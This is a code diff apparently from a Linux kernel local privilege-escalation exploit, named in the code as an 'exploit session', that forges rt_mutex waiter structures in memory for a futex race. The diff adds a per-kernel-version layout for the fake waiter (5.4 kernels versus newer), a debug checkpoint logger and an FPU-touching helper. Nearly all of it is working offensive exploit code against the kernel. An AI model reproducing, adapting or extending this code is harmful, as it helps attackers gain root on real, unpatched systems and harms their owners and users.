@@ -45,6 +45,20 @@ namespace lsprivilege::support {
         (void) fsync(STDOUT_FILENO);
     }
 
+    void checkpoint(char tag) noexcept {
+        static int live_fd = -2;
+        if (live_fd == -2) {
+            char path[320];
+            const auto &cfg = config::runtime_config_snapshot();
+            snprintf(path, sizeof(path), "%s/live.log", cfg.home_dir.c_str());
+            live_fd = open(path, O_WRONLY | O_CREAT | O_APPEND | O_CLOEXEC, 0600);
+        }
+        if (live_fd < 0) return;
+        const char line[2] = {tag, '\n'};
+        (void) !write(live_fd, line, sizeof(line));
+        (void) fsync(live_fd);
+    }
+
     [[noreturn]] void fail_stop_dirty_race(const char *reason,
                                            int32_t error_number) noexcept {
         pr_error("terminal dirty race: %s errno=%d; stopping native process\n",
@@ -151,6 +165,12 @@ namespace lsprivilege::support {
 
     void disable_rseq_for_thread(void) {
         return;
+    }
+
+    void touch_fpu(void) {
+        volatile double value = 1.0;
+        value = value * 1.5 + 0.25;
+        (void) value;
     }
 
     long futex_op(uint32_t *uaddr, int32_t op, uint32_t val,
@@ -397,10 +417,18 @@ namespace lsprivilege::support {
                     *request, write_layout);
                 put64(p, kernel::W0_OFF + 0x30, waiter_task); /* task */
                 put64(p, kernel::W0_OFF + 0x38, (session::g_exploit_session.heap.current.fake_lock)); /* lock */
-                put32(p, kernel::W0_OFF + 0x40, 0); /* wake_state */
-                put32(p, kernel::W0_OFF + 0x44, kernel::FAKE_WAITER_PRIO); /* prio */
-                put64(p, kernel::W0_OFF + 0x48, 0); /* deadline */
-                put64(p, kernel::W0_OFF + 0x50, 0); /* ww_ctx */
+                const bool waiter54 =
+                        std::string_view(session::g_exploit_session.profile.release())
+                            .starts_with("5.4.");
+                if (waiter54) {
+                    put32(p, kernel::W0_OFF + 0x40, kernel::FAKE_WAITER_PRIO); /* prio */
+                    put64(p, kernel::W0_OFF + 0x48, 0); /* deadline */
+                } else {
+                    put32(p, kernel::W0_OFF + 0x40, 0); /* wake_state */
+                    put32(p, kernel::W0_OFF + 0x44, kernel::FAKE_WAITER_PRIO); /* prio */
+                    put64(p, kernel::W0_OFF + 0x48, 0); /* deadline */
+                    put64(p, kernel::W0_OFF + 0x50, 0); /* ww_ctx */
+                }
             } else {
                 /* 6.6 rt_mutex_waiter with rb_node tree/pi_tree */
                 put64(p, kernel::W0_OFF + 0x00, 1);
